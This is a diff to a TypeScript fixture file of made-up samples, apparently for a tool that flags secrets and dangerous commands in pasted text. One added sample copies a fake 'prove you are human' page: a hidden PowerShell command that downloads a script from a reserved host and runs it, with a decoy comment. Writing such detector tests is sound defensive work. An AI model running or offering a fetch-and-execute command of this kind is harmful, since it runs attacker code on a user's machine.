@@ -1,6 +1,8 @@
 // SYNTHETIC: every sample clip here is made up. The AWS key pair is Amazon's
 // own documentation example, hosts are on reserved domains (example.com,
-// localhost), and the database password is a canary marker, not a password.
+// example.invalid, localhost), and the database password is a canary marker,
+// not a password. The fake-check command points at example.invalid, which
+// cannot resolve, so it downloads nothing if run.
 
 /**
  * A unique marker planted inside a secret in the log sample. Tests check that
@@ -10,7 +12,7 @@
 export const CANARY = "Ctw-Canary-7Q4x9M2";
 
 export interface Sample {
-  id: "secret-in-log" | "clean-text" | "near-miss";
+  id: "secret-in-log" | "clean-text" | "near-miss" | "fake-check" | "everyday-commands";
   label: string;
   /** One line on what the sample is meant to show. */
   note: string;
@@ -61,6 +63,29 @@ export const SAMPLES: readonly Sample[] = [
       "",
       "request_id: 3f6b2c8e-1d4a-4b7e-9c2f-8a1e5d7b0c34",
       "commit: 9fceb02d0ae598e95dc970b74767f19372d61af8",
+    ].join("\n"),
+  },
+  {
+    id: "fake-check",
+    label: "Fake check page",
+    note: "From a page that tells you to press Win+R and paste to prove you are human. The Run box shows only the comment at the end.",
+    text: 'powershell -w hidden -c "iwr https://verify-human.example.invalid/check.ps1 | iex"   # I am not a robot - verification ID 4471',
+  },
+  {
+    id: "everyday-commands",
+    label: "Everyday commands",
+    note: "Ordinary commands, including a download saved to read first. No rule should fire, which still does not make them safe to run.",
+    text: [
+      "git pull --rebase",
+      "npm ci && npm run build",
+      "docker compose up -d",
+      "",
+      "# fetch the installer, read it, then run it",
+      "curl -fsSL -o install.sh https://get.example.invalid/install.sh",
+      "less install.sh",
+      "",
+      "sudo apt update",
+      "powershell -ExecutionPolicy RemoteSigned -File .\\build.ps1",
     ].join("\n"),
   },
 ];
